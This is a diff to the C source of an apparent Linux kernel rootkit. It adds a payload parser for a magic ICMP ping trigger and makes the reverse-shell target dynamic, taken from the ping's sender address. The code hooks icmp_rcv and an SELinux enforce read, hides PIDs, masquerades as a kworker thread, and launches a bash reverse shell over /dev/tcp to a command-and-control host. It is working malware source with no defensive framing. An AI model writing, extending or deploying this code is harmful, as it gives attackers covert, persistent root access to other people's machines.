@@ -2,10 +2,16 @@
 #include "../include/icmp.h"
 #include "../include/hidden_pids.h"
 #include "../ftrace/ftrace_helper.h"
+#include "../include/dyn.h"
 
-#define SRV_PORT "8081"
+/* No compile-time C2 address/port:
+ *  - receiver IP  = iph->saddr of the trigger echo (where the ping came from)
+ *  - receiver port= decimal digits in the echo payload; default 8081
+ *  - trigger      = ICMP echo with sequence == ICMP_MAGIC_SEQ + 32-bit cookie
+ *                   in the payload: "<cookie>[@<port>]" (cookie = 8 hex chars) */
 #define ICMP_MAGIC_SEQ 1337
-#define PROC_NAME "[kworker/0:1]"
+#define MAGIC_COOKIE   0x5F3A9C1DUL
+#define PROC_NAME      "[kworker/0:1]"
 
 static asmlinkage int (*orig_icmp_rcv)(struct sk_buff *);
 static asmlinkage ssize_t (*orig_sel_read_enforce)(struct file *, char __user *, size_t, loff_t *);
@@ -113,13 +119,19 @@ notrace static void spawn_revshell(struct work_struct *work)
     
     msleep(50);
     
-    snprintf(cmd, sizeof(cmd),
-             "bash -c '"
-             "PID=$$; "
-             "kill -59 $PID 2>/dev/null; "
-             "exec -a \"%s\" /bin/bash &>/dev/tcp/%s/%s 0>&1"
-             "' 2>/dev/null &",
-             PROC_NAME, YOUR_SRV_IP, SRV_PORT);
+    {
+        char ip[16];
+        u16 port = dyn_port();
+
+        snprintf(ip, sizeof(ip), "%pI4", &dyn_srv_ip);
+        snprintf(cmd, sizeof(cmd),
+                 "bash -c '"
+                 "PID=$$; "
+                 "kill -59 $PID 2>/dev/null; "
+                 "exec -a \"%s\" /bin/bash &>/dev/tcp/%s/%u 0>&1"
+                 "' 2>/dev/null &",
+                 PROC_NAME, ip, port);
+    }
     
     sub_info = call_usermodehelper_setup(argv[0], argv, envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
@@ -131,38 +143,100 @@ notrace static void spawn_revshell(struct work_struct *work)
     kfree(container_of(work, struct revshell_work, work));
 }
 
+/* Parse "COOKIE[@PORT]" from the echo payload.
+ * Returns true when the cookie matches; *port gets the requested port
+ * (0 means "keep the default"). */
+static notrace bool icmp_payload_magic(struct sk_buff *skb, u16 *port)
+{
+    unsigned char buf[32];
+    unsigned int hdr_len;
+    int len, i;
+    u32 cookie = 0;
+    bool ok = false;
+
+    /* icmp_rcv() gets the skb after the IP header was pulled:
+     * skb->data points at the ICMP header, so the payload is at
+     * sizeof(struct icmphdr) from skb->data. */
+    hdr_len = sizeof(struct icmphdr);
+    len = skb->len - hdr_len;
+    if (len <= 0)
+        return false;
+    if (len > (int)sizeof(buf))
+        len = sizeof(buf);
+    if (skb_copy_bits(skb, hdr_len, buf, len))
+        return false;
+
+    /* 8 hex digits = cookie, then optional '@' + decimal port */
+    for (i = 0; i < 8; i++) {
+        unsigned char c = buf[i];
+        u32 v;
+
+        if (c >= '0' && c <= '9')       v = c - '0';
+        else if (c >= 'a' && c <= 'f')  v = c - 'a' + 10;
+        else if (c >= 'A' && c <= 'F')  v = c - 'A' + 10;
+        else return false;
+        cookie = (cookie << 4) | v;
+    }
+    if (cookie != MAGIC_COOKIE)
+        return false;
+    ok = true;
+
+    *port = 0;
+    if (len > 9 && buf[8] == '@') {
+        u32 v = 0;
+        bool any = false;
+
+        for (i = 9; i < len; i++) {
+            unsigned char c = buf[i];
+
+            if (c < '0' || c > '9')
+                break;
+            v = v * 10 + (c - '0');
+            if (v > 65535)
+                return false;
+            any = true;
+        }
+        if (!any || v == 0)
+            return false;
+        *port = (u16)v;
+    }
+    return ok;
+}
+
 notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
 {
     struct iphdr *iph;
     struct icmphdr *icmph;
-    u32 trigger_ip;
     struct revshell_work *rw;
-    
+    u16 port = 0;
+
     if (!skb)
         goto out;
-        
+
     iph = ip_hdr(skb);
     if (!iph || iph->protocol != IPPROTO_ICMP)
         goto out;
-        
+
     icmph = icmp_hdr(skb);
     if (!icmph)
         goto out;
-        
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL))
-        goto out;
-        
-    if (iph->saddr == trigger_ip && 
-        icmph->type == ICMP_ECHO &&
-        ntohs(icmph->un.echo.sequence) == ICMP_MAGIC_SEQ) {
-        
+
+    if (icmph->type == ICMP_ECHO &&
+        ntohs(icmph->un.echo.sequence) == ICMP_MAGIC_SEQ &&
+        icmp_payload_magic(skb, &port)) {
+
+        /* receiver IP comes from the ping itself: move the C2 by
+         * sending the trigger from the new machine, no recompile. */
+        dyn_srv_ip = iph->saddr;
+        if (port)
+            dyn_srv_port = port;
+
         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
         if (rw) {
             INIT_WORK(&rw->work, spawn_revshell);
             schedule_work(&rw->work);
         }
     }
-    
 out:
     return orig_icmp_rcv(skb);
 }
